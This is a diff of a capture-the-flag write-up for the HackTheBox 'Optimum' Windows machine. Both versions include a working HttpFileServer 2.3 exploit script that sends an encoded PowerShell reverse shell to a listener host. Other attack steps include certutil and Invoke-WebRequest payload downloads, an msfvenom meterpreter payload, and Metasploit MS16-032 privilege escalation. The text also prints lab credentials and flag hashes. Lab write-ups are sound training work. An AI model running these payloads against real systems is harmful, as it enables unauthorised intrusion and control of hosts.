@@ -1,8 +1,8 @@
 ---
 description: >-
-  Optium HackTheBox Easy Windows machine writeup covering HttpFileServer 2.3
-  Exploitation (RCE), System Enumeration - Windows Exploit Suggester, Windows
-  Server 12 (MS16-032) (Privilege Escalation), with
+  Optimum HackTheBox Easy Windows writeup covering HFS 2.3 RCE and MS16-032
+  privilege escalation.
+hidden: true
 icon: windows
 layout:
   width: default
@@ -22,6 +22,8 @@ layout:
     visible: false
   actions:
     visible: true
+  anchors:
+    visible: true
 tags:
   - ctf-writeup
   - hackthebox
@@ -36,233 +38,223 @@ tags:
   - privilege-escalation
 ---
 
-# Optium HackTheBox Writeup
+# Optimum HackTheBox Writeup
 
 {% embed url="https://app.hackthebox.com/machines/6" %}
 
 {% hint style="warning" %}
-**Skills:**
+**Techniques**
 
-* HttpFileServer 2.3 Exploitation (RCE)
-* System Enumeration - Windows Exploit Suggester
-* Windows Server 12 (MS16-032) (Privilege Escalation)
+* HttpFileServer 2.3 remote code execution
+* Windows host enumeration
+* MS16-032 local privilege escalation
 {% endhint %}
 
 ## Reconnaissance
 
-**Workspace Setup:**
+### Prepare the workspace
 
-Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
-
-<figure><img src="../../../.gitbook/assets/image (2469).png" alt="" width="563"><figcaption></figcaption></figure>
-
-**VPN Connectivity Check**
-
-Check VPN connectivity to ensure stable communication with the target machine.
-
-<figure><img src="../../../.gitbook/assets/image (2470).png" alt="" width="563"><figcaption></figcaption></figure>
-
-**Open Port Discovery with Nmap:**
-
-Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
+Create a dedicated directory for the machine:
 
 ```bash
-nmap --open -p- -sS --min-rate 5000 -vvv -n -Pn 10.10.10.8 -oG allPorts
+mkdir Optimum
+cd Optimum
 ```
 
-<figure><img src="../../../.gitbook/assets/{2A4D02E9-3F5C-40F4-AA42-05F0A0DD3E29}.png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (1015).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Open Port Analysis with extractPorts:**
+The `127` TTL suggests that the target runs Windows.
 
-Using the extractPorts function to in a concise format display open ports and copy them into the clipboard (80)
+<figure><img src="../../../.gitbook/assets/image (1016).png" alt="" width="563"><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/image (2471).png" alt="" width="563"><figcaption></figcaption></figure>
+### Discover open ports
 
-Port Version Scan with Nmap:
-
-Use Nmap to scan service versions and save the output in the "targeted" file:
+Scan every TCP port and save the results:
 
 ```bash
-nmap -sCV -p80 10.10.10.8 -oN targeted
+sudo nmap -p- --open -sS -n -Pn --min-rate 5000 10.129.5.151 -oG allPorts
 ```
 
-<figure><img src="../../../.gitbook/assets/image (2472).png" alt=""><figcaption></figcaption></figure>
+Nmap identifies port `80` as the only open port.
 
-To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file:
+<figure><img src="../../../.gitbook/assets/image (1018).png" alt=""><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/{E147D6CF-06B9-40E8-8BF6-7B51ADAB6152}.png" alt="" width="563"><figcaption></figcaption></figure>
+### Identify the web service
 
-## **Exploitation**
-
-### **Port 80 : HttpFileServer 2.3**
-
-A web server HttpFileServer 2.3 was discovered. After searching, this version is vulnerable to remote code execution (NCE).
-
-<figure><img src="../../../.gitbook/assets/{731A3DDC-DEAA-4E3E-AA5C-B44C842E17CD}.png" alt=""><figcaption></figcaption></figure>
-
-<figure><img src="../../../.gitbook/assets/image (2473).png" alt="" width="503"><figcaption></figcaption></figure>
-
-### **Exploit research**
-
-Command:
+Run version detection and default scripts against port `80`:
 
 ```bash
-searchsploit -m windows/remote/49584.py
+sudo nmap -sCV -p80 10.129.5.151 -oN targeted
 ```
 
-{% embed url="https://www.exploit-db.com/exploits/39161" %}
+<figure><img src="../../../.gitbook/assets/image (1017).png" alt=""><figcaption></figcaption></figure>
 
-**Python Script Custom**
+The target runs HttpFileServer 2.3.
 
-<figure><img src="../../../.gitbook/assets/image (2474).png" alt=""><figcaption></figcaption></figure>
+This version has a known remote code execution vulnerability.
 
-**Python Script Custom**
+```bash
+searchsploit httpfileserver
+```
 
-The script must be modified to include the following parameters:
+<figure><img src="../../../.gitbook/assets/image (1019).png" alt=""><figcaption></figcaption></figure>
 
-* `LHOST` : votre IP locale (VPN).
-* `LPORT`: local listening port (ex. 4444).
-* `RHOST`: target IP.
-* `RPORT`: port of vulnerable service (e.g. 80).
+### Exploit HFS 2.3
 
-```python
+Use the following Python script to send an encoded PowerShell reverse shell. Update the listener and target values first:
+
+```bash
+import requests
+import urllib
 import base64
-import os
-import urllib.request
-import urllib.parse
 
-lhost = "10.10.14.12"
-lport = 4444
-rhost = "10.10.10.8"
-rport = 80
+lhost = '10.10.15.2' # Change this
+lport = '1234'        # Change this
+rhost = '10.129.5.151' # Change this
+rport = '80'        # Change this
 
-# Define the command to be written to a file
-command = f'$client = New-Object System.Net.Sockets.TCPClient("{lhost}",{lport}); $stream = $client.GetStream(); [byte[]]$bytes = 0..65535|%{{0}}; while(($i = $stream.Read($bytes,0,$bytes.Length)) -ne 0){{; $data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i); $sendback = (Invoke-Expression $data 2>&1 | Out-String ); $sendback2 = $sendback + "PS " + (Get-Location).Path + "> "; $sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2); $stream.Write($sendbyte,0,$sendbyte.Length); $stream.Flush()}}; $client.Close()'
+command = '$client = New-Object System.Net.Sockets.TCPClient("' + lhost + '",' + lport + ');$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()'
 
-# Encode the command in base64 format
-encoded_command = base64.b64encode(command.encode("utf-16le")).decode()
-print("/nEncoded the command in base64 format...")
+command_bytes = command.encode('utf-16le')
+base64_bytes = base64.b64encode(command_bytes)
+encodedcommand = base64_bytes.decode('ascii')
 
-# Define the payload to be included in the URL
-payload = f'exec|powershell.exe -ExecutionPolicy Bypass -NoLogo -NonInteractive -NoProfile -WindowStyle Hidden -EncodedCommand {encoded_command}'
+payload = 'exec|powershell.exe -ep bypass -encodedcommand ' + encodedcommand 
 
-# Encode the payload and send a HTTP GET request
-encoded_payload = urllib.parse.quote_plus(payload)
-url = f'http://{rhost}:{rport}/?search=%00{{.{encoded_payload}.}}'
-urllib.request.urlopen(url)
-print("/nEncoded the payload and sent a HTTP GET request to the target...")
+encodedpayload = urllib.parse.quote_plus(payload)
 
-# Print some information
-print("/nPrinting some information for debugging...")
-print("lhost: ", lhost)
-print("lport: ", lport)
-print("rhost: ", rhost)
-print("rport: ", rport)
-print("payload: ", payload)
+url = 'http://' + rhost + ':' + rport + '/?search=%00{.' + encodedpayload + '.}'
 
-# Listen for connections
-print("/nListening for connection...")
-os.system(f'nc -nlvp {lport}')
+r = requests.get(url)
+
+if r.status_code == 200:
+    print('GET Request Sent')
+else:
+    print('Failed to Send Request')
 ```
 
-Listen to your machine:
+Start a listener before running the script:
 
 ```bash
-rlwrap nc -nlvp 4444
+rlwrap nc -nvlp 1234
 ```
 
-<figure><img src="../../../.gitbook/assets/{7D74FA44-9B58-4A85-B29F-DB73C112364F}.png" alt=""><figcaption></figcaption></figure>
+Run the exploit from your local machine:
 
-### Flag user.txt :)
-
-<figure><img src="../../../.gitbook/assets/{57879AB5-FF32-420A-86D7-FD92EE985043}.png" alt="" width="563"><figcaption></figcaption></figure>
-
-## **Privilege Escalation**
-
-### **winPEAS Enumeration** <a href="#winpeas-enumeration" id="winpeas-enumeration"></a>
-
-We launched the winPEAS tool to perform recognition on the target machine via winrm. The aim is to discover sensitive information and identify potential vulnerabilities.
-
-{% embed url="https://github.com/carlospolop/PEASS-ng/releases/tag/20220717" %}
-
-**Download and run winPEAS**
-
-```
-Invoke-WebRequest -Uri "http://10.10.14.12/winPEASx64.exe" -OutFile "winPEAS.exe"
-./winPEAS.exe
+```bash
+python3 rce.py
 ```
 
-<figure><img src="../../../.gitbook/assets/{B96B1BEF-3D88-4DE0-8DF3-1D78B38CB2FD}.png" alt=""><figcaption></figcaption></figure>
+The target connects back with a PowerShell reverse shell.
 
-This allowed us to discover critical information, such as passwords and details about the version of the operating system.
+<figure><img src="../../../.gitbook/assets/image (1021).png" alt=""><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/{14CF745C-F1A6-42BF-AE0E-A392FC2358A1}.png" alt=""><figcaption></figcaption></figure>
+### Capture the user flag
 
-**Discovered Words of Pass**
+{% code overflow="wrap" %}
+```bash
+type C:\Users\kostas\Desktop\user.txt
+```
+{% endcode %}
 
-`kostas:kdeEjDowkS*`
+* f2f8d68c549c18e1b94d2c99207e3022
 
-In addition, the tool revealed that the machine was running Windows Server 2012 R2 Standard, a vulnerable version with an associated exploit for climbing privileges via the kernel.
+<figure><img src="../../../.gitbook/assets/image (1022).png" alt=""><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/{658C8C8D-AFCC-4458-A750-A49B85BEF8C8}.png" alt=""><figcaption></figcaption></figure>
+## Privilege escalation
 
-### Kernel Exploitation:
+### Identify the escalation path
 
-We looked for specific Windows Server 2012 R2 exploits for local escalation of privileges. The **MS16-032** exploit proved to be relevant for this version of Windows.
+Inspect the target operating system:
 
-{% embed url="https://github.com/SecWiki/windows-kernel-exploits" %}
+{% code overflow="wrap" %}
+```bash
+systeminfo
+```
+{% endcode %}
 
-* **MS16-032** for Windows 2012 R2 (local privilege escalation).
+The target runs Windows Server 2012 R2.
+
+<figure><img src="../../../.gitbook/assets/image (1023).png" alt=""><figcaption></figcaption></figure>
+
+The host is vulnerable to the MS16-032 x64 kernel escalation.
 
 {% embed url="https://github.com/SecWiki/windows-kernel-exploits/tree/master/MS16-032" %}
 
-### **Reverse Shell via Metasploit**
+Download the exploit repository and locate the compiled payload:
 
-We then created a.exe file to establish a shell reverse from Metasploit. The following steps were taken:
+{% code overflow="wrap" %}
+```bash
+windows-kernel-exploits/MS16-032/x64/ms16-032.exe
+```
+{% endcode %}
 
-Listening to Metasploit:
+### Transfer the exploit
+
+Start an SMB server in the directory containing the exploit:
+
+{% code overflow="wrap" %}
+```bash
+sudo /home/jordan/.local/bin/smbserver.py share $(pwd) -smb2support
+```
+{% endcode %}
+
+Copy the executable to the target:
 
 ```bash
-use exploit/multi/handler
-set payload windows/x64/meterpreter/reverse_tcp
-set LHOST 10.10.14.12
-set LPORT 4444
-exploit -j
+copy \\10.10.15.2\share\ms16-032.exe .
 ```
 
-Create payload `shell.exe` with the following command:
-
-<pre class="language-bash"><code class="lang-bash"><strong>msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.14.12 LPORT=4444 -f exe -o shell.exe
-</strong></code></pre>
-
-Transfer paymentload using a Python HTTP server and `certutil`:
+<figure><img src="../../../.gitbook/assets/image (1024).png" alt=""><figcaption></figcaption></figure>
 
 ```bash
-python3 -m http.server
+copy \\10.10.15.2\share\MS16-032.ps1 .
 ```
 
-```powershell
-certutil.exe -f -urlcache -split http://10.10.14.12:8000/shell.exe
+The PowerShell payload is unavailable on this host.
+
+<figure><img src="../../../.gitbook/assets/image (1026).png" alt=""><figcaption></figcaption></figure>
+
+### Exploit MS16-032 with Metasploit
+
+Use Metasploit as an alternative:
+
+{% code overflow="wrap" %}
+```bash
+search ms16-032
 ```
+{% endcode %}
 
-Once the file was transferred, we managed to establish a Meterpreter session (session 1).
+<figure><img src="../../../.gitbook/assets/image (1053).png" alt=""><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/{E5EC4AAC-05B1-49B0-A905-6BE38E958335}.png" alt=""><figcaption></figcaption></figure>
+Select the MS16-032 module and run it against the active session:
 
-### **Exploitation Vulnerability MS16-032**
+{% code overflow="wrap" %}
+```bash
+use 0 
 
-After obtaining access to the machine, we looked for the vulnerable exploit in Metasploit:
+set SESSION 2
 
-`exploit/windows/local/ms16_032_secondary_logon_handle_privesc`
+run
 
-<figure><img src="../../../.gitbook/assets/{C17F2E45-D535-442F-8595-F9E1656ECA02}.png" alt="" width="563"><figcaption></figcaption></figure>
+getuid
+```
+{% endcode %}
 
-We set sessions, set `LHOST` and `LPORT`, and select the Windows x64 target to avoid conflict. After the exploit was completed, we obtained full access to the target system.
+The session now runs as `NT AUTHORITY\SYSTEM`.
 
-<figure><img src="../../../.gitbook/assets/{B41B6ED5-23DE-4E9C-8FB5-914445EE515F}.png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (1058).png" alt=""><figcaption></figcaption></figure>
 
-### Flag root :)
+### Capture the root flag
 
-<figure><img src="../../../.gitbook/assets/image (2475).png" alt=""><figcaption></figcaption></figure>
+{% code overflow="wrap" %}
+```bash
+type C:\Users\Administrator\Desktop\root.txt
+```
+{% endcode %}
 
-<figure><img src="../../../.gitbook/assets/{99D019C2-02A3-4AC1-8036-8BE015B4814F}.png" alt="" width="523"><figcaption></figcaption></figure>
+* 0d795fff7eac20e753543b412dfa5c34
+
+<figure><img src="../../../.gitbook/assets/image (1065).png" alt=""><figcaption></figcaption></figure>
+
+<figure><img src="../../../.gitbook/assets/image (1070).png" alt="" width="361"><figcaption></figcaption></figure>
